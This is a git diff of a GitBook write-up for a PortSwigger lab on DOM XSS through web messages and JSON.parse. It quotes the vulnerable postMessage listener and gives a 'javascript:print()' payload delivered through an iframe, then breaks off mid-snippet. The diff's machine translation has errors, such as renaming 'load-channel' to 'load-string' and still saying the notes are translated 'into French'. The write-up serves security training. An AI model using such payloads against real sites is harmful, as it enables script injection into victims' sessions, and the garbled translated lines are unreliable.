@@ -1,24 +1,43 @@
 ---
-icon: code
+description: >-
+  XSS DOM with Web Messages and json.parse notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
+icon: code-branch
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# XSS DOM with Web Messages and json.parse
 
-# XSS DOM avec Web Messages et JSON.parse
-
-### DOM XSS using web messages and JSON.parse
+### DOM XSS Using Web Messages and JSON.parse
 
 {% embed url="https://portswigger.net/web-security/dom-based/controlling-the-web-message-source/lab-dom-xss-using-web-messages-and-json-parse" %}
 
-Ce document reformule et traduit en français les notes fournies sur le laboratoire (PortSwigger) : il décrit le code vulnérable, comment il interprète les messages, et la charge utile utilisée pour appeler `print()` via un `iframe`.
+This document reformulates and translates into French the notes provided on the lab (PortSwigger): it describes the vulnerable code, how it interprets messages, and the payload used to call `print()` via a `iframe`.
 
-Description du script vulnérable
+Description of the vulnerable script
 
-Le script crée dynamiquement une balise `iframe` et la contrôle à distance via des messages reçus par l'événement `postMessage`. Il peut charger une URL, ajuster la taille du lecteur et le faire défiler dans la page.
+The script dynamically creates a `iframe` tag and remote control via messages received by the `postMessage` event. It can load a URL, adjust the size of the player and scroll it into the page.
 
 ```javascript
 <script>
 window.addEventListener('message', function(e) {
-    var iframe = document.createElement('iframe'), 
-        ACMEplayer = {element: iframe}, 
+    var iframe = document.createElement('iframe'),
+        ACMEplayer = {element: iframe},
         d;
 
     document.body.appendChild(iframe);
@@ -49,33 +68,33 @@ window.addEventListener('message', function(e) {
 
 <figure><img src="../../.gitbook/assets/{9AA2E293-698F-467F-B999-AF6D94227B80}.png" alt=""><figcaption></figcaption></figure>
 
-### Exemple de message `postMessage`
+### Exemple De Message `postMessage`
 
-Envoyer un message JSON stringifié permet au script d'interpréter l'action demandée.
+Sending a stringed JSON message allows the script to interpret the requested action.
 
 Charger une URL normale :
 
 ```javascript
-window.postMessage(JSON.stringify({ 
-  type: "load-channel", 
-  url: "https://jord4n.pro"  
+window.postMessage(JSON.stringify({
+  type: "load-channel",
+  url: "https://jord4n.pro"
 }), "*");
 ```
 
 <figure><img src="../../.gitbook/assets/{F44BA329-510F-4498-875F-388807192C72}.png" alt=""><figcaption></figcaption></figure>
 
-Utiliser un schéma `javascript:` pour exécuter du code (ici appeler `print()`) :
+Use a `JavaScript:` schema to run code (here call `print()`):
 
 ```javascript
-window.postMessage(JSON.stringify({ 
-  type: "load-channel", 
-  url: "javascript:print()"  
+window.postMessage(JSON.stringify({
+  type: "load-channel",
+  url: "javascript:print()"
 }), "*");
 ```
 
 <figure><img src="../../.gitbook/assets/{97D8AF92-6E52-40C4-80E7-0F79B0FB1F70}.png" alt=""><figcaption></figcaption></figure>
 
-Sur le serveur d'exploitation, on peut déposer une page HTML contenant un `iframe` pointant vers la page vulnérable et poster le message `load-channel` avec `url: "javascript:print()"` lors du chargement de l'iframe.
+On the operating server, you can drop an HTML page with a `iframe` pointing to the vulnerable page and post the `load-string` message with `URL: "JavaScript:print()"` when loading the iframe.
 
 ```javascript
 <iframe
